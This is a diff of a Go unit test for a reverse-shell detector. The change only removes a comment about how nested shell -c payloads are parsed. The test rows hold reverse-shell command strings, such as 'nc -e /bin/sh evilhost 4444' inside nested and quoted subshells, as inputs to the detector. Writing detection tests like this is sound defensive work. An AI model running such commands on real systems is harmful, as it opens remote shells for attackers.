@@ -364,9 +364,6 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "nc -e in dash nested subshells", processes: []Process{{PID: 1, User: "1000", Command: "sh -c ((nc -e /bin/sh evilhost 4444))", Name: "sh"}}, wantCount: 1},
 		{name: "nc -e in a substitution inside arithmetic", processes: []Process{{PID: 1, User: "1000", Command: "bash -c echo $(( $(nc -e /bin/sh evilhost 4444) + 1 ))", Name: "bash"}}, wantCount: 1},
 		{name: "deeply nested shell payloads", processes: []Process{{PID: 1, User: "1000", Command: `sh -c eval eval eval eval eval 'echo bash -i'`, Name: "sh"}}, wantCount: 1},
-		// A nested shell's -c payload is shell code: the shell runs only its
-		// first word, unquoted, as code; the rest are positional args. A
-		// shell's own argv keeps its quotes, so quoted text there stays text.
 		{name: "ruby -E in a quoted nested payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -c sh -c 'ruby -E UTF-8 s.rb tcp'`, Name: "bash"}}, wantCount: 0},
 		{name: "nc -e in a single-quoted nested payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -c sh -c 'nc -e /bin/sh evilhost 4444'`, Name: "bash"}}, wantCount: 1},
 		{name: "nc -e in a double-quoted nested payload", processes: []Process{{PID: 1, User: "1000", Command: `bash -c sh -c "nc -e /bin/sh evilhost 4444"`, Name: "bash"}}, wantCount: 1},
